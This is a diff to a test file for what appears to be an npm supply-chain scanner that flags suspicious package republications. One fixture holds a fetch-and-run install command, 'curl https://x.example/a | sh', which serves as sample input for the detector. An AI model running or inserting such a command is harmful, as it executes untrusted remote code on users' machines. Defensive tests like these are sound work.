@@ -6,6 +6,7 @@ import { after, describe, it } from 'node:test';
 
 import { inspect } from '../src/inspect.ts';
 import { scan } from '../src/scan.ts';
+import { NO_SETTINGS } from './helpers/env.ts';
 import { fakeFetch } from './helpers/fake-fetch.ts';
 import { tgz } from './helpers/tarball.ts';
 
@@ -57,7 +58,7 @@ async function judge(age: number, versions: Record<string, Version>) {
   await writeFile(join(dir, 'package.json'), JSON.stringify({ dependencies: { lib: '1.0.2' } }));
   const entry = { version: '1.0.2', resolved: `${NPM}/lib/-/lib-1.0.2.tgz` };
   await writeFile(lockfile, JSON.stringify({ lockfileVersion: 3, packages: { '': { dependencies: { lib: '1.0.2' } }, 'node_modules/lib': entry } }));
-  const common = { lockfile, failOn: 'suspect' as const, env: {}, now: () => NOW, http: { fetch: net.fetch, attempts: 1, backoffMs: 0 } };
+  const common = { lockfile, failOn: 'suspect' as const, env: NO_SETTINGS, now: () => NOW, http: { fetch: net.fetch, attempts: 1, backoffMs: 0 } };
   const scanned = await scan({ ...common, cacheDir: join(dir, 'a') });
   const asked = net.calls.filter((c) => c.url.startsWith(`${NPM}/lib`)).map((c) => `${c.method === 'HEAD' ? 'HEAD ' : ''}${c.url.slice(NPM.length)}${c.accept?.startsWith('application/vnd.npm') ? ' short' : ''}`);
   const signals = scanned.findings.flatMap((f) => f.signals);
@@ -80,7 +81,7 @@ describe('a change that was published twice', () => {
     ['no provenance', twice({ proven: true }, {}), ['provenance-dropped']],
     ['an install script', twice({}, { command: 'node i.js' }), ['new-install-script']],
     ['a dependency from git', twice({}, { dependencies: { x: 'git+https://git.example/x.git' } }), ['remote-dependency']],
-    ['a risky command in place of another', twice({ command: 'node i.js' }, { command: 'curl https://x.example/a | sh' }), ['risky-install-script']],
+    ['a risky command in place of another', twice({ command: 'node i.js' }, { command: 'curl https://x.example/a | sh' }), ['risky-install-script', 'install-capability-added']],
   ];
   for (const [what, versions, codes] of cases) {
     it(`is seen at any age: ${what}`, async () => {
